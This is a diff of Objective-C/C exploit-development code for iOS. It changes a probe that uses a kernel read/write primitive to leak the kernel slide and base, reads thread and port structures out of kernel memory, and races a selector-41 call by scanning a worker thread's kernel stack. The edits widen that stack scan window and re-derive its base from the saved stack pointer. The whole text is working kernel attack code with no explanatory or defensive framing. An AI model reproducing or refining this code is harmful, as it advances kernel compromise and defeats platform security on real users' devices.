@@ -546,9 +546,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1u.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1v.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1u (traceFd=%d path=%@; cursor-gated pre-marshal sel41 race on Cat-A slots)", gTraceFd, tracePath);
+      TXMP1_LOG(@"TXMP1 PROBE START v1v (traceFd=%d path=%@; cursor-gated pre-marshal sel41 race on Cat-A slots)", gTraceFd, tracePath);
       int st = -1;
       for (int attempt = 0; attempt < 8; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -565,13 +565,8 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           return;
       }
       KRWInfo info = krw_info();
-      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx (entering 8s hold before worker)", info.kernelSlide, info.kernelBase);
-      for (int hi = 0; hi < 4; hi++) {
-          sleep(2);
-          uint64_t kbMagic = 0;
-          krw_kreadbuf(info.kernelBase, &kbMagic, 8);
-          TXMP1_LOG(@"HOLD t=%d krw_kreadbuf base low32=%#x", (hi+1)*2, (unsigned int)(kbMagic & 0xffffffffULL));
-      }
+      TXMP1_LOG(@"krw ready slide=%#llx base=%#llx", info.kernelSlide, info.kernelBase);
+      sleep(2);
       gKmapMin = 0xffffff8000000000ULL;
       gKmapMax = 0xffffffff00000000ULL;
 
@@ -594,7 +589,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       uint8_t allow0 = 0; TXMP1Read(txmAS + 0x30, &allow0, 1);
       TXMP1_LOG(@"txmAS=%#llx type24=%u allow0=%u csflags=%#x pmap=%#llx map=%#llx", (unsigned long long)txmAS, asType24, allow0, csflags0, (unsigned long long)pmap, (unsigned long long)map);
 
-      gEStage = 0; gEStop = 0; gEPort = 0; gECycles = 0; gP1mMode = 3;
+      gEStage = 0; gEStop = 0; gEPort = 0; gECycles = 0; gP1mMode = 0;
       for (int i = 0; i < P1M_NMODES; i++) { gP1mOps[i] = 0; gP1mOK[i] = 0; gP1mErr[i] = 0; }
       pthread_t wth;
       pthread_create(&wth, NULL, P1mWorker, NULL);
@@ -607,19 +602,19 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       BOOL rok = RCDemoResolvePortKobject(lay->self_task, (mach_port_t)gEPort, &wThreadPort);
       TXMP1_LOG(@"STEP post-port-resolve rok=%d wThreadPort=%#llx", rok, (unsigned long long)wThreadPort);
       uint64_t ksBase = 0;
+      uint64_t ssCanonGlobal = 0;
       if (rok && wThreadPort >= gKmapMin && wThreadPort < gKmapMax) {
-          TXMP1_LOG(@"STEP pre-ks-read");
           uint64_t ksRaw = TXMP1Read64(wThreadPort + 0xf0);
-          TXMP1_LOG(@"STEP ksRaw=%#llx, next ss", (unsigned long long)ksRaw);
           uint64_t ssRaw = TXMP1Read64(wThreadPort + 0x150);
           uint64_t ssCanon = RCDemoPointerForAccess(ssRaw);
-          if ((ksRaw & 0x3fffULL) == 0 && ksRaw >= gKmapMin && ksRaw + 0x4000 <= gKmapMax && ssCanon >= ksRaw && ssCanon < ksRaw + 0x4000) {
-              ksBase = ksRaw;
+          TXMP1_LOG(@"ksRaw=%#llx ssRaw=%#llx ssCanon=%#llx", (unsigned long long)ksRaw, (unsigned long long)ssRaw, (unsigned long long)ssCanon);
+          if (ssCanon >= gKmapMin && ssCanon < gKmapMax) {
+              ssCanonGlobal = ssCanon;
+              ksBase = (ssCanon & ~0x3fffULL) - 0x4000ULL; // 16KB below SP page -> 32KB window covers stack frames around SP
           }
       }
-      TXMP1_LOG(@"wThreadPort=%#llx ksBase=%#llx verified=%d", (unsigned long long)wThreadPort, (unsigned long long)ksBase, ksBase != 0);
-
-      uint8_t* buf = (uint8_t*)malloc(0x4000);
+      TXMP1_LOG(@"scanBase(ksBase)=%#llx ssCanon=%#llx valid=%d", (unsigned long long)ksBase, (unsigned long long)ssCanonGlobal, ksBase != 0);
+      uint8_t* buf = (uint8_t*)malloc(0x8000);
       uint8_t allowAfter = allow0;
       int hitMode = 3;
 
@@ -638,15 +633,15 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                   clock_gettime(CLOCK_MONOTONIC, &sn);
                   double el = (double)(sn.tv_sec - s0.tv_sec) + (double)(sn.tv_nsec - s0.tv_nsec) / 1e9;
                   if (el >= 1.5) break;
-                  if (krw_kreadbuf(ksBase, buf, 0x4000) != KRWStatusOK) continue;
-                  for (uint32_t o = 0x40; o <= 0x3e00; o += 8) {
+                  if (krw_kreadbuf(ksBase, buf, 0x8000) != KRWStatusOK) continue;
+                  for (uint32_t o = 0x40; o <= 0x7f00; o += 8) {
                       uint64_t csPtr = P1mRd64(buf + o + 8);
                       if (csPtr != ksBase + o + 0xd8) continue;
                       uint64_t pPtr = P1mRd64(buf + o);
                       if ((pPtr & 7) || pPtr < csPtr || (pPtr - csPtr) > 0x50 || ((pPtr - csPtr) & 0xf)) continue;
                       uint32_t pOff = (uint32_t)(pPtr - ksBase);
                       uint32_t csOff = (uint32_t)(csPtr - ksBase);
-                      if (pOff + 0x20 > 0x4000 || csOff + 8 > 0x4000 || pOff < 0x100) continue;
+                      if (pOff + 0x20 > 0x8000 || csOff + 8 > 0x8000 || pOff < 0x100) continue;
                       uint32_t sel = P1mRd32(buf + pOff);
                       uint32_t na = P1mRd32(buf + pOff + 0xc);
                       uint32_t nout = P1mRd32(buf + pOff + 0x10);
